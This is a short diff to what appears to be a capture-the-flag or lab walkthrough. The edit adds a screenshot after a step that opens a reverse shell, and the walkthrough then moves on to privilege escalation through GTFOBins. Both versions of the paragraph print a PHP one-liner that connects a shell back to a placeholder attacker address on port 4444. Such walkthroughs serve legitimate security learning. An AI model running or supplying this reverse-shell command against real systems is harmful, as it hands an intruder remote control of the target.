@@ -59,6 +59,10 @@ There’s [https://www.revshells.com/](https://www.revshells.com/) which I sugge
 
 ![image](https://github.com/user-attachments/assets/127781eb-c3de-4bdb-abae-fbceba7e69a1)
 
-Executing the command `php -r '$sock=fsockopen("YOUR.IP.ADDRESS.LOCAL",4444);$proc=proc_open("sh", array(0=>$sock, 1=>$sock, 2=>$sock),$pipes);'` enables you to get a reverse shell. Now you should be able to see the files on the terminal. But it seems you're not able to go deeper in to the system structure. We need to be able to escalate our privileges to become the root.
+Executing the command `php -r '$sock=fsockopen("YOUR.IP.ADDRESS.LOCAL",4444);$proc=proc_open("sh", array(0=>$sock, 1=>$sock, 2=>$sock),$pipes);'` enables you to get a reverse shell. 
+
+![image](https://github.com/user-attachments/assets/ba6af7ca-09f2-4d09-8098-f40f8d3ca797)
+
+Now you should be able to see the files on the terminal. But it seems you're not able to go deeper in to the system structure. We need to be able to escalate our privileges to become the root.
 
 Through [https://gtfobins.github.io/gtfobins/ssh/](https://gtfobins.github.io/gtfobins/ssh/) we'll be able to find exploits we can run here in this environment.
